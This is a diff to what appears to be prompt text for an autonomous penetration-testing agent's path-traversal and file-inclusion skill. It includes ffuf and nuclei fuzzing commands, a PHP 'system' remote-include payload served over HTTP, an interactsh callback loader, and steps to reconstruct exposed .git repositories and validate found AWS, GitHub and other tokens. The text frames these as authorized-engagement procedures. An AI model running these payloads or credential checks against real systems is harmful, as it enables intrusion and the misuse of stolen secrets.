@@ -156,10 +156,11 @@ High-yield surface patterns:
 - Static-file servers fronted by nginx with `alias`-style locations
 - File-upload temporary paths (race window for inclusion before relocation)
 
-When the graph is empty, fuzz hidden file-handling paths with ffuf:
+When the graph is empty, fuzz hidden file-handling paths with ffuf (other lists:
+the `wordlists` tool with `{{"action": "search", "category": "web/dirs"}}`, adding `tech` once the stack is known):
 
 ```
-execute_ffuf({{"args": "-w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -u http://TARGET/FUZZ -mc 200,301,302,403 -ac -noninteractive"}})
+execute_ffuf({{"args": "-w /opt/wordlists/web/dirs/sl-raft-medium-directories.txt -u http://TARGET/FUZZ -mc 200,301,302,403 -ac -noninteractive"}})
 ```
 
 For per-parameter discovery on a known endpoint use `execute_arjun` to surface
@@ -406,19 +407,32 @@ abandoning the sink -- a failed LOCAL read never proves an inclusion sink dead.
 RFI needs (a) a sink that fetches+interprets a URL and (b) a server the TARGET
 can reach. Two delivery modes; ALWAYS try Mode 1 first:
 
-**Mode 1 -- self-hosted on your own box (NO external OOB; always available).**
-In an isolated lab / internal engagement the target usually has NO internet
-egress but CAN reach an attacker host on a network it shares. Host the payload
-yourself and point the sink at your own IP -- this is in-band, in-scope infra
-you control, so it does NOT depend on the external-OOB toggle:
+**Mode 1 -- self-hosted on your own box (NO external OOB; needs a target-reachable
+inbound port).** Your Kali sandbox exposes exactly ONE inbound port the target can
+reach: your reverse handler port. Mode 1 works ONLY when you have one; if you do not,
+skip to Mode 2 (interactsh). This is in-band, in-scope infra you control, so it does NOT
+depend on the external-OOB toggle.
 
-1. Find an address the target can reach you on: enumerate every network your
-   box shares with the target plus the target's default gateway
-   (`kali_shell` -> `ip -o addr`, `ip route`). On container/bridged labs the
-   shared-subnet IP or the `.1` gateway is almost always routable back to you.
-2. Stand up a plain HTTP server serving your payload file:
+1. Two DIFFERENT numbers, both from the "Pre-Configured Payload Settings" block -- do
+   NOT read your address from `ip -o addr` (the container's view, not what the target
+   reaches) and do NOT use 8000 (the sandbox's own service):
+   - the server LISTENS on your handler port: the pool port, or `4444` when a tunnel is
+     active (its ReverseListenerBindPort). With ngrok these two differ.
+   - the TARGET's URL is the block's `LHOST:LPORT` (LPORT is the public port a tunnel
+     forwards in, or the pool port).
+2. That listen port is your reverse handler's: run `jobs` (msfconsole) / `ss -ltn`
+   FIRST -- while this HTTP server holds the port, NO Metasploit handler can bind it, for
+   ANY of your chats, so free it as soon as the proof lands. Serve a DEDICATED folder
+   holding only the payload file (never serve `/tmp`: execute_code leaves scripts with
+   target creds there), capture the PID, and confirm the bind with a curl to localhost
+   (a backgrounded `(... &)` prints success even when the bind FAILED). Keep python the ONLY
+   backgrounded command -- setup joined by `;`, every stream redirected, the log OUTSIDE the
+   served folder: backgrounding an `&&` list holds kali_shell's output pipe open until its
+   300 s timeout, `$!` is then the subshell (killing it leaves python serving), and a log
+   inside the folder is readable by the target:
    ```
-   kali_shell({{"command": "mkdir -p /tmp/rfi && printf '%s' '<?php system(\\"id\\"); ?>' > /tmp/rfi/p.php && cd /tmp/rfi && (python3 -m http.server 8000 >/tmp/rfi.log 2>&1 &) && echo up"}})
+   kali_shell({{"command": "mkdir -p /tmp/rfi && printf '%s' '<?php system(\\"id\\"); ?>' > /tmp/rfi/p.php; python3 -m http.server <listen_port> --directory /tmp/rfi >/tmp/rfi.srv.log 2>&1 </dev/null & echo $!"}})
+   kali_shell({{"command": "curl -s http://127.0.0.1:<listen_port>/p.php >/dev/null && echo up"}})
    ```
 3. **Match the sink's exact path construction.** Inclusion sinks frequently
    CONCATENATE a fixed suffix onto your input -- the code may be
@@ -427,16 +441,17 @@ you control, so it does NOT depend on the external-OOB toggle:
    must live at that appended suffix under your server root. Recover the suffix
    from an error/warning, a redirect, or by diffing which path the sink reports
    missing; then create it. Example: if the appended suffix were `/loader.php`,
-   serve `/tmp/rfi/loader.php` and pass `param=http://<your-ip>:8000` so the sink
-   builds `http://<your-ip>:8000/loader.php`. If nothing is appended, host any
-   name and pass the full URL to it.
+   serve `/tmp/rfi/loader.php` and pass `param=http://LHOST:LPORT` so the sink builds
+   `http://LHOST:LPORT/loader.php` (LHOST:LPORT from the block). If nothing is appended,
+   host any name and pass the full URL to it.
 4. Fire the include and read command output INLINE:
    ```
-   execute_curl({{"args": "-s 'http://TARGET/vuln.ext?param=http://YOUR_IP:8000'"}})
+   execute_curl({{"args": "-s 'http://TARGET/vuln.ext?param=http://LHOST:LPORT'"}})
    ```
    A remote include that executes returns your payload's OUTPUT in the response
    body (Level-4 RCE), not merely a network ping. Prove execution with a
-   harmless `id`/`uname -a` first, then read the objective.
+   harmless `id`/`uname -a` first, then read the objective, then `kill <that PID>` to
+   free the handler port.
 
 Scheme/round-trip variants when the plain `http://` form is rejected:
 ```
@@ -577,10 +592,11 @@ For broad fuzzing of file/path parameters with nuclei LFI templates:
 execute_nuclei({{"args": "-u http://TARGET -tags lfi,fileinclusion,traversal -severity critical,high,medium -timeout 10"}})
 ```
 
-For deep ffuf-driven fuzzing of a known traversal sink with payload lists:
+To learn which file names a known sink serves, fuzz its parameter with a file-name list
+(the wordlist catalog holds no traversal payloads: build those from the steps above):
 
 ```
-execute_ffuf({{"args": "-w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -u 'http://TARGET/download?file=FUZZ' -mc 200,301 -fs 0 -ac -noninteractive"}})
+execute_ffuf({{"args": "-w /opt/wordlists/web/files/sl-raft-small-files.txt -u 'http://TARGET/download?file=FUZZ' -mc 200,301 -fs 0 -ac -noninteractive"}})
 ```
 
 Long-running ffuf / nuclei runs (>120s) should go to a file and be polled:
@@ -900,8 +916,10 @@ setting `OOB callback`=True.
 
 ### Step 1: Start interactsh-client as a background process
 
+Replace `RUN` with a short random token you pick once for this workflow (for example the output of `openssl rand -hex 4`) and reuse it in every file name: all your chats share your sandbox's `/tmp`, so a fixed name would read another chat's callbacks as this one's.
+
 ```
-kali_shell({"command": "interactsh-client -server OOB_PROVIDER -json -v > /tmp/interactsh.log 2>&1 & echo $!"})
+kali_shell({"command": "interactsh-client -server OOB_PROVIDER -json -v > /tmp/interactsh-RUN.log 2>&1 & echo $!"})
 ```
 
 Replace `OOB_PROVIDER` with the configured value from the settings block.
@@ -910,7 +928,7 @@ Replace `OOB_PROVIDER` with the configured value from the settings block.
 ### Step 2: Read the registered callback domain
 
 ```
-kali_shell({"command": "sleep 5 && head -20 /tmp/interactsh.log"})
+kali_shell({"command": "sleep 5 && head -20 /tmp/interactsh-RUN.log"})
 ```
 
 Look for the `.OOB_PROVIDER` domain (e.g. `abc123xyz.oast.fun`). This is your
@@ -942,12 +960,19 @@ A successful HTTP callback to interactsh proves the sink fetches remote URLs
 payload and observe a second-stage callback from the executed code:
 
 ```
-kali_shell({"command": "echo '<?php file_get_contents(\\"http://REGISTERED_DOMAIN/exec.txt\\"); ?>' > /tmp/payload.php"})
-kali_shell({"command": "python3 -m http.server 8000 --directory /tmp & echo $!"})
-# expose the server via chisel/ngrok if behind NAT, then point the RFI at it.
-# If the target shares a network with you (isolated lab / internal engagement),
-# skip the tunnel entirely: serve on your shared-network IP and point the RFI
-# straight at http://<your-shared-ip>:8000/ -- see Step 4C Mode 1 (no OOB needed).
+# Serve the loader on your ONE target-reachable inbound port exactly as Step 4C Mode 1:
+# the server LISTENS on your handler port (pool port, or 4444 with a tunnel, its
+# ReverseListenerBindPort); the TARGET reaches you at the block's LHOST:LPORT (the public
+# port a tunnel forwards in). That is your reverse handler's port -- `jobs` / `ss -ltn`
+# first, it blocks every handler on that port across all your chats while it runs, and
+# `kill` it once the proof lands. Never serve /tmp (execute_code leaves scripts with
+# target creds there); use a dedicated folder with only the loader. Not 8000; no `ip -o addr`.
+# Start form as Mode 1: setup joined by `;`, python ALONE in the background, all streams
+# redirected, the log outside the served folder.
+kali_shell({"command": "mkdir -p /tmp/rfi2 && echo '<?php file_get_contents(\\"http://REGISTERED_DOMAIN/exec.txt\\"); ?>' > /tmp/rfi2/loader.php; python3 -m http.server <listen_port> --directory /tmp/rfi2 >/tmp/rfi2.srv.log 2>&1 </dev/null & echo $!"})
+kali_shell({"command": "curl -s http://127.0.0.1:<listen_port>/loader.php >/dev/null && echo up"})
+# Point the RFI at http://LHOST:LPORT/loader.php (from the block). With NO reachable
+# inbound port, stay on the interactsh fetch-proof above instead.
 ```
 
 A `/exec.txt` HTTP callback in the interactsh log = remote code executed
@@ -971,7 +996,7 @@ the interactsh log, the wrapper resolved -- weak but useful Level 1.
 
 ```
 kali_shell({"command": "kill SAVED_PID 2>/dev/null"})
-kali_shell({"command": "rm -f /tmp/interactsh.log /tmp/payload.php"})
+kali_shell({"command": "rm -f /tmp/interactsh-RUN.log /tmp/payload.php"})
 ```
 """
 
@@ -1205,4 +1230,113 @@ zip:///uploads/<hash>.zip%23payload.php
 
 When a similar pattern matches your target, cite the precedent in the finding
 evidence -- it sharpens the report and helps the remediation team find a fix.
+"""
+
+
+# Route-exposure parts: they load only when recon's route exposure scan is on
+# (ROUTE_EXPOSURE_ENABLED), after this skill's other parts, so a project without
+# the module gets a byte-identical prompt. PATH_TRAVERSAL_EXPOSED_FILES is a
+# TEMPLATE whose only placeholders are its own two status words.
+from .route_exposure_shared import (  # noqa: E402
+    RECORD_CONTRACT as _RECORD_CONTRACT,
+    SAFETY_RULES as _SAFETY_RULES,
+    VALUES_IN_FILES as _VALUES_IN_FILES,
+    candidate_query as _candidate_query,
+    escape as _escape,
+)
+
+PATH_TRAVERSAL_EXPOSED_FILES = _escape("""
+## EXPOSED FILES RECON FOUND (.git, .env, config, backups, secrets)
+
+A traversal REACHES a file; a file the web root serves directly is still this
+skill's when recon flagged it. Recon's route exposure scan wrote these as findings a
+signature proves (`needs_agent_confirmation=false`); your job is the minimal proof of
+each, recorded against its id. Values stay in kali files, always.
+
+**Pull them**, version control first:
+""" + _candidate_query(["vcs_exposure", "env_file", "config_file", "backup_file", "secret_in_response"],
+                       pending=False) + """
+A request about exposed files covers every finding this pull returns, whichever kinds
+it names: prove each one, not only the `.git` or `.env` the request mentions.
+
+**Minimal proofs** (always allowed):
+
+| Kind | Recipe | Proof |
+| --- | --- | --- |
+| vcs_exposure (.git) | execute_curl `/.git/HEAD` and `/.git/config` into files, read the ref from HEAD, curl `/.git/<ref>`, curl that ONE loose object `/.git/objects/xx/...`; an execute_code script inflates it with `zlib.decompressobj().decompress(data, 65536)`. HEAD and config alone prove nothing (any static page can say `ref:` or `[core]`), and one walk proves every vcs_exposure finding of that base URL: record each finding's id with it | the inflated header starts `commit `; print the tree hash prefix only |
+| vcs_exposure (.svn / .hg) | curl `/.svn/wc.db` with `Range: bytes=0-15`, or `/.hg/requires` | the SQLite magic or the known header |
+| env_file, config_file | curl the file into /tmp (256 KiB at most, else a Range); the script counts KEY=value lines, matches secret shapes by detector name, prints names and counts | two or more KEY=value lines (env), `<configuration>` (config) |
+| backup_file | HEAD, then `Range: bytes=0-1023`; the script reads the magic | an archive, SQL or PHP-source magic, different from the original file's answer |
+| secret_in_response | fetch the route into a file; the script re-runs the shape match | the same detector names as the finding's secret_types |
+
+Record each with `vulnerability_confirmed` and its id. A credential you saw is a
+SEPARATE `credential_found` entry with NO ids (its value never written anywhere).
+
+**Settings for this part:**
+- git reconstruction: {git_reconstruct}
+- secret validation: {validate_secrets}
+
+When git reconstruction is ENABLED: proving an exposed `.git` includes reconstructing
+it this run. After the minimal `.git` proof, request `transition_phase` to exploitation
+for the reconstruct step below; do not complete the session while the reconstruction is
+still pending. When git reconstruction is DISABLED: do not download repository objects
+beyond the four above (HEAD, config, the ref, one object). When secret validation is ENABLED:
+once a file's proof is recorded, validate every secret-shaped key it holds with the
+part below, one identity call per key, before you complete. When it is DISABLED: do
+not call any third-party API with a found secret.
+
+In EVERY phase, the exploitation phase included, for these artifacts: never `git clone`,
+`wget -r` or otherwise walk or mirror an exposed `.git` (the reconstruct step, when it
+is enabled, is the only repository fetch), and never download a backup archive in
+full: HEAD and `Range` reads only.
+""" + _VALUES_IN_FILES + _RECORD_CONTRACT + _SAFETY_RULES).replace(
+    "{{git_reconstruct}}", "{git_reconstruct}").replace("{{validate_secrets}}", "{validate_secrets}")
+
+PATH_TRAVERSAL_GIT_RECONSTRUCT = """
+## RECONSTRUCT AN EXPOSED .git (enabled: switch on and data exfiltration allowed by the RoE)
+
+EXPLOITATION phase. From the informational phase, record the minimal proofs first,
+then request `transition_phase` to exploitation naming this step, and run it once the
+operator approves; do not complete the session with it still pending. Everything
+stays in kali under `/tmp/rex-git-<id>/`.
+
+1. Start a background job with job_spawn, `tool_name: execute_code`: a Python script
+   that walks refs, then commits, trees and blobs from `<base>/.git/`, inflating each
+   object with `zlib.decompressobj().decompress(data, 65536)`, and writes the tree to
+   `/tmp/rex-git-<id>/`. Bounds: 500 objects, 20 MiB in total, 240 s of wall clock
+   (inside the sandbox's own subprocess timeout; do not claim a longer budget). Cap
+   the object count to finish, and say so when the cap was hit.
+2. kali_shell: `betterleaks dir /tmp/rex-git-<id> --report-format json --report-path /tmp/rex-git-<id>.leaks.json`
+3. One execute_code step prints the counts by rule only, then
+   `shutil.rmtree('/tmp/rex-git-<id>')`, removes the report, and prints
+   `os.listdir('/tmp')` filtered to `rex-git-<id>` to PROVE the deletion (fs_list
+   cannot see kali's /tmp).
+4. Evidence: the object count, the file count, the secret counts by rule, and the
+   head commit's hash prefix. Nothing else.
+
+The reconstructed tree is never printed: no file and no line of it reaches this
+conversation, not even to review the source. A review script prints file names,
+sizes and the counts of named patterns only, before the tree is deleted.
+
+There is no git-dumper in the sandbox, and never `git clone` the URL: a
+misconfigured `.git` does not serve `info/refs`, so it fails anyway.
+"""
+
+PATH_TRAVERSAL_VALIDATE_SECRETS = """
+## VALIDATE A SECRET FROM AN EXPOSED FILE (enabled by its switch)
+
+One execute_code script reads the secret from the kali file it was written to,
+never from this conversation, and calls only an identity endpoint:
+
+| Provider (detector) | Call | Valid when |
+| --- | --- | --- |
+| AWS access key | `boto3.client('sts').get_caller_identity()` | no error; print the account id's hash prefix |
+| GitHub token | `GET https://api.github.com/user` | 200; print the login's hash prefix |
+| GitLab token | `GET https://gitlab.com/api/v4/user` | 200 |
+| Slack token | `POST https://slack.com/api/auth.test` | `"ok": true` |
+| anything else | none | "not validated" |
+
+The script prints the provider, valid or invalid, and the hash prefix. Record a valid
+key as `credential_found` with NO ids. Say in your final answer that a canary token
+alerts its owner when it is used.
 """
